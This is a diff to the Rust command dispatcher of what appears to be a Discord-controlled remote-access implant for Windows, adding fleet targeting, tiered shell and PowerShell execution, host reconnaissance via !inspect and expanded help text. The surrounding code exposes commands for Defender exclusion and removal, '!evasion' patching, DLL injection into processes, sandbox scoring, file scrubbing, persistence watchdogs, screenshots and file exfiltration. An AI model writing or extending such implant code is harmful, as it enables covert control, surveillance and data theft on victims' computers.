@@ -2,12 +2,62 @@
 use std::time::Duration;
 
 use crate::cmd;
-use crate::net;
 use crate::os;
 
 use super::run::{restart, Ctx};
-use super::util::{is_elevated, is_hex64, pe_is_dll, sandbox_score, uptime, valid_pe};
+use super::target;
+use super::util::{
+    self, host_name, is_elevated, is_hex64, pe_is_dll, sandbox_score, uptime, valid_pe,
+};
 use super::VERSION;
+
+/// Every word the dispatcher may take as a command instead of a bare line.
+pub fn known(w: &str) -> bool {
+    matches!(
+        w,
+        "agents"
+            | "a"
+            | "group"
+            | "tag"
+            | "log"
+            | "inspect"
+            | "off"
+            | "help"
+            | "status"
+            | "ls"
+            | "id"
+            | "run"
+            | "r"
+            | "shell"
+            | "cmd"
+            | "exec"
+            | "psh"
+            | "psh2"
+            | "set"
+            | "get"
+            | "put"
+            | "screenshot"
+            | "evasion"
+            | "clean"
+            | "defender"
+            | "inject"
+            | "mods"
+            | "watchdog"
+            | "token"
+            | "guild"
+            | "chan"
+            | "allow"
+            | "deny"
+            | "rollback"
+            | "update"
+            | "uninstall"
+            | "exit"
+            | "kill"
+            | "sleep"
+            | "wake"
+            | "ip"
+    )
+}
 
 /// Cmdlet shape (Verb-Noun, `$env:`, common verbs) selects PowerShell.
 fn looks_ps(s: &str) -> bool {
@@ -54,6 +104,7 @@ fn run_ps(line: &str, v2: bool) -> cmd::Out {
         s = format!("[exit {code}]");
     }
     let mut o = cmd::Out::t(s).code();
+    o.status = Some(code);
     o = o.lvl(if code == 0 {
         cmd::Level::Success
     } else {
@@ -85,7 +136,150 @@ pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out 
         "exec" => "exec",
         _ => "builtin",
     };
+    let me = {
+        let s = ctx.st.lock().unwrap();
+        (
+            s.get("node").unwrap_or_default(),
+            s.get("tag").unwrap_or_default(),
+        )
+    };
+    let norm = |id: &str| -> String {
+        if id == "self" || id == "me" {
+            me.0.clone()
+        } else {
+            id.to_string()
+        }
+    };
+    let is_me = |id: &str| {
+        !id.is_empty()
+            && (id.eq_ignore_ascii_case(&me.0)
+                || (!me.1.is_empty() && id.eq_ignore_ascii_case(&me.1)))
+    };
     match name {
+        "agents" | "a" => {
+            let s = ctx.st.lock().unwrap();
+            let host = host_name();
+            let user = cmd::user_name();
+            let seen = s
+                .get("seen")
+                .and_then(|v| v.parse::<u64>().ok())
+                .unwrap_or(0);
+            let f = arg.trim().to_ascii_lowercase();
+            let terms: Vec<&str> = f
+                .split_whitespace()
+                .filter(|t| !t.starts_with("--"))
+                .collect();
+            if !terms.is_empty() {
+                let hay = format!("{} {} {host} {user}", me.0, me.1).to_ascii_lowercase();
+                if !terms.iter().all(|t| hay.contains(t.trim_matches('*'))) {
+                    out.skip = true;
+                }
+            }
+            if !out.skip {
+                let state = if seen == 0 {
+                    "idle"
+                } else if util::now().saturating_sub(seen) < 600 {
+                    "live"
+                } else {
+                    "stale"
+                };
+                let ago = if seen == 0 {
+                    "never".into()
+                } else {
+                    format!("{}m", util::now().saturating_sub(seen) / 60)
+                };
+                out.text = format!(
+                    "{:<5}{:<17}{}@{}  {}  {}",
+                    me.0, me.1, user, host, state, ago
+                );
+                out.code = true;
+            }
+        }
+        "group" => {
+            let (g, t) = arg.split_once(' ').unwrap_or((arg, ""));
+            if g.is_empty() || t.trim().is_empty() {
+                out.text = "usage: !group <name> <targets>".into();
+            } else {
+                let t = t.trim().to_string();
+                let hit = target::resolve(
+                    &t,
+                    &target::Me {
+                        node: me.0.clone(),
+                        tag: me.1.clone(),
+                        host: host_name().to_ascii_lowercase(),
+                        user: cmd::user_name().to_ascii_lowercase(),
+                    },
+                    &ctx.st.lock().unwrap().prefixed("grp_"),
+                )
+                .is_some();
+                let mut s = ctx.st.lock().unwrap();
+                s.set(&format!("grp_{g}"), &t);
+                s.flush();
+                if hit {
+                    out.text = format!("group {g}: {t}");
+                } else {
+                    out.skip = true;
+                }
+            }
+        }
+        "tag" => {
+            let (id, name) = arg.split_once(' ').unwrap_or((arg, ""));
+            let id = norm(id.trim());
+            if !is_me(&id) {
+                out.skip = true;
+            } else {
+                let mut s = ctx.st.lock().unwrap();
+                if name.trim() == "-" || name.trim().is_empty() {
+                    s.del("tag");
+                    out.text = "tag cleared".into();
+                } else {
+                    s.set("tag", name.trim());
+                    out.text = format!("tag: {}", name.trim());
+                }
+                s.flush();
+            }
+        }
+        "log" => {
+            let (id, n) = arg.split_once(' ').unwrap_or((arg, ""));
+            let id = norm(id.trim());
+            if !is_me(&id) {
+                out.skip = true;
+            } else {
+                let n = n.trim().parse::<usize>().unwrap_or(10).min(20);
+                let path = os::state::state_dir().join("log.txt");
+                let body = std::fs::read_to_string(path).unwrap_or_default();
+                let all: Vec<&str> = body.lines().collect();
+                let tail = &all[all.len().saturating_sub(n)..];
+                out.text = if tail.is_empty() {
+                    "no log".into()
+                } else {
+                    tail.join("\n")
+                };
+                out.code = true;
+            }
+        }
+        "inspect" => {
+            let mut it = arg.split_whitespace();
+            let id = norm(it.next().unwrap_or(""));
+            if !is_me(&id) {
+                out.skip = true;
+            } else {
+                let prop = it.next().unwrap_or("");
+                let refresh = it.any(|t| t == "--refresh");
+                out = inspect_out(ctx, prop, refresh);
+            }
+        }
+        "off" => {
+            let mut s = ctx.st.lock().unwrap();
+            if s.get("focus").is_some() {
+                s.del("focus");
+                s.del("focus_ts");
+                s.flush();
+                out.text = "focus cleared".into();
+            } else {
+                out.skip = true;
+            }
+        }
         "status" => {
             let s = ctx.st.lock().unwrap();
             let auth = s.get("auth").unwrap_or_else(|| {
@@ -197,66 +391,20 @@ pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out 
             out.code = true;
         }
         "help" => {
-            let rows = [
-                ("-- select", ""),
-                ("!ls", "this host"),
-                ("!all <cmd>", "every host"),
-                ("!sel <node|host> <cmd>", "matching hosts"),
-                ("!host <substr> <cmd>", "name contains"),
-                ("a bare line works:", "!sel 12ab Get-ChildItem"),
-                ("", ""),
-                ("-- run", ""),
-                ("<line>", "auto: builtin, shell, or PowerShell"),
-                ("  order", "builtin > PowerShell shape > shell"),
-                ("  footer", "-# via ... shows the tier used"),
-                ("!cmd / !psh / !shell", "force that tier"),
-                ("!shell <line>", "own shell: | ; && > %VAR%"),
-                ("!cmd <line>", "cmd /c line"),
-                ("!psh <line>", "PowerShell hidden"),
-                ("!psh2 <line>", "PowerShell v2"),
-                ("!exec <prog> [args]", "direct spawn"),
-                ("", ""),
-                ("-- files", ""),
-                ("!get <path>", "download"),
-                ("!put <path> + attachment", "upload"),
-                ("!screenshot", "screen capture"),
-                ("", ""),
-                ("-- agent", ""),
-                ("!status", "health, last exit"),
-                ("!ip", "public IP"),
-                ("!sleep <s>", "park the link"),
-                ("!kill", "kill the running command"),
-                ("!exit", "stop this agent"),
-                ("", ""),
-                ("-- more", ""),
-                ("!allow <id|all|clear>", "allowlist"),
-                ("!deny <id>", "drop from allowlist"),
-                ("!token [<t>|clear]", "bot token"),
-                ("!guild <id>", "switch guild"),
-                ("!chan <id>", "pin channel"),
-                ("!update <src> <hmac>", "signed update"),
-                ("!rollback", "restore previous"),
-                ("!watchdog [on|system|off]", "recovery task"),
-                ("!evasion", "patch state"),
-                ("!clean", "scrub files"),
-                ("!defender [status|list|exclude|remove]", "Defender"),
-                ("!inject <pid> <dll>", "load a DLL"),
-                ("!mods <pid>", "modules"),
-                ("!uninstall", "remove all"),
-            ];
-            out.text = rows
-                .iter()
-                .map(|(k, v)| {
-                    if k.starts_with("--") {
-                        k.to_string()
-                    } else if v.is_empty() {
-                        String::new()
-                    } else {
-                        format!("{k:<40}{v}")
-                    }
-                })
-                .collect::<Vec<_>>()
-                .join("\n");
+            let topic = arg.trim().to_ascii_lowercase();
+            let text = match topic.as_str() {
+                "" => "fleet\n!agents [filter]  !on <targets>  !off\n!group <name> <targets>   !tag <id> <name>\n\nread\n!status   !inspect <id> [prop] [--refresh]   !log <id> [n]\n\nexecute\n!run [--shell|--cmd|--psh|--ps2|--exec] [--full|--quiet] <line>\n<line> under focus\n\nfiles\n!get <path>   !put <path> + attachment   !screenshot\n\ncontrol\n!kill   !sleep <s>   !wake   !exit\n\nconfig / maintain\n!set token|chan|guild|allow|watchdog …   !evasion\n!update <src> <hmac>   !rollback   !clean   !inject   !mods   !uninstall\n\n!help target|observe|run|files|control|config|maintain",
+                "target" | "select" | "on" => "!on b1b            focus on a device\n!on b1b,c3d <line> one-off on two\n!on all <line>     fleet       all! confirms destructive\n!on *fin* <line>   glob over tag/host\n!on last <line>    previous set     -b1b excludes\n!on b1b --dry <line>  resolve only\n!off               clear focus (15 min idle too)\n!group finance b1b,c3d   then !on @finance\n!tag b1b finance-pc",
+                "run" | "exec" => "!run whoami                      shell auto\n!run Get-Process                 PowerShell auto (cmdlet shape)\n!run --cmd dir /s                force cmd\n!run --psh Get-Service           force PowerShell\n!run --ps2 Get-Service           PowerShell v2\n!run --exec notepad.exe          direct spawn\n--full / --quiet                 whole output / exit code only\nDefault: last 30 lines; >9 KB becomes out.txt",
+                "files" => "!get C:\\path\\file              download (8 MiB cap)\n!put C:\\path + attachment       upload (8 MiB cap)\n!screenshot                      PNG of the desktop",
+                "observe" | "inspect" | "log" => "!agents [filter]                 devices, id/tag/user@host\n!status                          health of the addressed agent\n!inspect b1b                     properties and ages\n!inspect b1b os|net|disks|av|installed|users|env\n!inspect b1b processes|firewall|eventlogs --refresh\n!log b1b [n]                     last answers",
+                "control" => "!kill     kill the running child\n!sleep 600  park 10 min (max 7 days)\n!wake     cancel a park\n!exit     stop the agent      all! for the fleet",
+                "config" | "set" => "!set token [<t>|clear]   !set chan <id>   !set guild <id>\n!set allow <id|all|clear>   !set allow -<id>   !set watchdog [on|system|off]\n!evasion\nConfig restarts the agent and is single-target only",
+                "maintain" => "!update <https url|attachment> <hmac64>\n!rollback   !clean   !uninstall\n!inject <pid> <dll>   !mods <pid>",
+                "agents" => "!agents            everyone\n!agents fin        id/tag/host/user filter\n!agents --stale    oldest first",
+                _ => "no such topic — try: target, observe, run, files, control, config, maintain",
+            };
+            out.text = text.into();
             out.code = true;
         }
         "shell" => out = cmd::run_shell(arg),
@@ -266,12 +414,69 @@ pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out 
         // A selector tail without "!" lands here, so "!sel 12ab Get-ChildItem"
         // works without knowing the tiers.
         "run" | "r" => {
-            if arg.trim().is_empty() {
-                out.text = "usage: <line> — e.g. !sel 12ab Get-ChildItem".into();
-            } else if looks_ps(arg) {
-                out = run_ps(arg, false);
+            let mut tier = "";
+            let mut want_full = false;
+            let mut want_quiet = false;
+            let mut rest = arg.trim();
+            loop {
+                if let Some(r) = rest.strip_prefix("--shell ") {
+                    tier = "shell";
+                    rest = r;
+                } else if let Some(r) = rest.strip_prefix("--cmd ") {
+                    tier = "cmd";
+                    rest = r;
+                } else if let Some(r) = rest.strip_prefix("--psh ") {
+                    tier = "psh";
+                    rest = r;
+                } else if let Some(r) = rest.strip_prefix("--psh2 ") {
+                    tier = "ps2";
+                    rest = r;
+                } else if let Some(r) = rest.strip_prefix("--ps2 ") {
+                    tier = "ps2";
+                    rest = r;
+                } else if let Some(r) = rest.strip_prefix("--exec ") {
+                    tier = "exec";
+                    rest = r;
+                } else if rest == "--full" || rest.starts_with("--full ") {
+                    want_full = true;
+                    rest = rest.trim_start_matches("--full").trim_start();
+                } else if rest == "--quiet" || rest.starts_with("--quiet ") {
+                    want_quiet = true;
+                    rest = rest.trim_start_matches("--quiet").trim_start();
+                } else {
+                    break;
+                }
+            }
+            let rest = rest.trim();
+            if rest.is_empty() {
+                out.text =
+                    "usage: !run [--shell|--cmd|--psh|--ps2|--exec] [--full|--quiet] <line>".into();
             } else {
-                out = cmd::run_shell(arg);
+                match tier {
+                    "shell" => out = cmd::run_shell(rest),
+                    "cmd" => out = cmd::run_cmd(rest),
+                    "psh" => out = run_ps(rest, false),
+                    "ps2" => out = run_ps(rest, true),
+                    "exec" => out = cmd::run(rest),
+                    _ if looks_ps(rest) => out = run_ps(rest, false),
+                    _ => out = cmd::run_shell(rest),
+                }
+                if tier == "exec" {
+                    out.via = "exec";
+                }
+                out.full = want_full;
+                out.quiet = want_quiet;
+            }
+        }
+        "set" => {
+            let (k, v) = arg.split_once(' ').unwrap_or((arg, ""));
+            match k {
+                "token" => out = handle(ctx, format!("!token {v}").trim_end(), files, msg_id),
+                "chan" => out = handle(ctx, format!("!chan {v}").trim_end(), files, msg_id),
+                "guild" => out = handle(ctx, format!("!guild {v}").trim_end(), files, msg_id),
+                "allow" => out = handle(ctx, format!("!allow {v}").trim_end(), files, msg_id),
+                "watchdog" => out = handle(ctx, format!("!watchdog {v}").trim_end(), files, msg_id),
+                _ => out.text = "usage: !set token|chan|guild|allow|watchdog …".into(),
             }
         }
         "psh" | "psh2" => out = run_ps(arg, name == "psh2"),
@@ -434,12 +639,7 @@ pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out 
             }
             out.text = t;
         }
-        "ip" => {
-            out.text = match net::http::get_public_ip() {
-                Some(ip) => ip,
-                None => "lookup failed".into(),
-            };
-        }
+        "ip" => out = handle(ctx, "!inspect self net", files, msg_id),
         "token" => {
             if arg == "clear" {
                 ctx.st.lock().unwrap().del("token");
@@ -513,34 +713,22 @@ pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out 
                     .map(|x| x.trim().to_string())
                     .collect();
                 for id in arg.split_whitespace() {
-                    if !v.iter().any(|x| x == id) {
+                    if let Some(x) = id.strip_prefix('-') {
+                        v.retain(|e| e != x);
+                    } else if !v.iter().any(|e| e == id) {
                         v.push(id.to_string());
                     }
                 }
-                s.set("allow", &v.join(","));
-                out.text = format!("allow: {}", v.join(","));
-            }
-        }
-        "deny" => {
-            let mut s = ctx.st.lock().unwrap();
-            let cur = s.get("allow").unwrap_or_default();
-            if cur.is_empty() {
-                out.text = "no allowlist (everyone allowed)".into();
-            } else {
-                let v: Vec<String> = cur
-                    .split(',')
-                    .filter(|x| !x.trim().is_empty() && x.trim() != arg)
-                    .map(|x| x.trim().to_string())
-                    .collect();
                 if v.is_empty() {
                     s.del("allow");
-                    out.text = "allowlist empty (everyone allowed)".into();
+                    out.text = "allowlist cleared".into();
                 } else {
                     s.set("allow", &v.join(","));
                     out.text = format!("allow: {}", v.join(","));
                 }
             }
         }
+        "deny" => out = handle(ctx, &format!("!allow -{arg}"), files, msg_id),
         "rollback" => {
             let t = os::persist::target();
             let old = t.with_extension("old");
@@ -633,6 +821,92 @@ pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out 
         out.level = cmd::Level::Error;
     }
     out
+}
+
+const RECORDED: &[&str] = &["os", "net", "disks", "av", "installed", "users", "env"];
+const LIVE: &[&str] = &["processes", "firewall", "eventlogs"];
+
+fn inspect_out(ctx: &Ctx, prop: &str, refresh: bool) -> cmd::Out {
+    let mut out = cmd::Out::default();
+    if prop.is_empty() {
+        let s = ctx.st.lock().unwrap();
+        let mut lines = Vec::new();
+        for p in RECORDED {
+            let ts = s
+                .get(&format!("rec_{p}_ts"))
+                .and_then(|v| v.parse::<u64>().ok())
+                .unwrap_or(0);
+            let age = if ts == 0 {
+                "never".into()
+            } else {
+                format!("{}m ago", util::now().saturating_sub(ts) / 60)
+            };
+            lines.push(format!("{p:<12}recorded   {age}"));
+        }
+        for p in LIVE {
+            lines.push(format!("{p:<12}live       --refresh"));
+        }
+        lines.push("status      health table".into());
+        out.text = lines.join("\n");
+        out.code = true;
+        return out;
+    }
+    if prop == "status" {
+        return handle(ctx, "!status", &[], "");
+    }
+    let live = LIVE.contains(&prop);
+    if !live && !RECORDED.contains(&prop) {
+        out.text = format!("err: unknown property {prop}");
+        return out;
+    }
+    if !live && !refresh {
+        let s = ctx.st.lock().unwrap();
+        if let (Some(v), Some(ts)) = (
+            s.get(&format!("rec_{prop}")),
+            s.get(&format!("rec_{prop}_ts")),
+        ) {
+            drop(s);
+            let ago = util::now().saturating_sub(ts.parse::<u64>().unwrap_or(0));
+            out.text = format!("recorded {}m ago\n{v}", ago / 60);
+            out.code = true;
+            return out;
+        }
+    }
+    let script = match prop {
+        "os" => "Get-CimInstance Win32_OperatingSystem | Select Caption,Version,BuildNumber,OSArchitecture,LastBootUpTime | Format-List".to_string(),
+        "net" => "Get-NetIPConfiguration | Select InterfaceAlias,IPv4Address,IPv4DefaultGateway | Format-List".to_string(),
+        "disks" => "Get-PSDrive -PSProvider FileSystem | Select Name,@{n='FreeGB';e={[math]::Round($_.Free/1GB,1)}},@{n='UsedGB';e={[math]::Round($_.Used/1GB,1)}} | Format-Table -Auto".to_string(),
+        "av" => "Get-MpComputerStatus | Select AMServiceEnabled,RealTimeProtectionEnabled,AntivirusSignatureAge,AntivirusEnabled | Format-List".to_string(),
+        "installed" => "Get-ItemProperty HKLM:\\Software\\Microsoft\\Windows\\CurrentVersion\\Uninstall\\* | Select DisplayName,DisplayVersion | Sort DisplayName | Format-Table -Auto".to_string(),
+        "users" => "Get-LocalUser | Select Name,Enabled,LastLogon | Format-Table -Auto".to_string(),
+        "env" => {
+            let mut v: Vec<String> = std::env::vars().map(|(k, val)| format!("{k}={val}")).collect();
+            v.sort();
+            out.text = v.join("\n");
+            out.code = true;
+            return out;
+        }
+        "processes" => "Get-Process | Sort CPU -Descending | Select -First 30 Name,Id,CPU | Format-Table -Auto".to_string(),
+        "firewall" => "Get-NetFirewallProfile | Select Name,Enabled | Format-Table -Auto".to_string(),
+        "eventlogs" => "Get-WinEvent -LogName System -MaxEvents 15 | Select TimeCreated,Id,LevelDisplayName,ProviderName | Format-Table -Auto".to_string(),
+        _ => String::new(),
+    };
+    let mut o = run_ps(&script, false);
+    o.text = o.text.trim_end().to_string();
+    if o.text.is_empty() {
+        o.text = "[no data]".into();
+    }
+    if !live && refresh || !live {
+        let mut s = ctx.st.lock().unwrap();
+        s.set(&format!("rec_{prop}"), &o.text);
+        s.set(&format!("rec_{prop}_ts"), &util::now().to_string());
+        s.flush();
+    }
+    if !live {
+        o.text = format!("recorded now\n{}", o.text);
+    }
+    o.code = true;
+    o
 }
 
 fn do_update(ctx: &Ctx, b: Vec<u8>) -> cmd::Out {
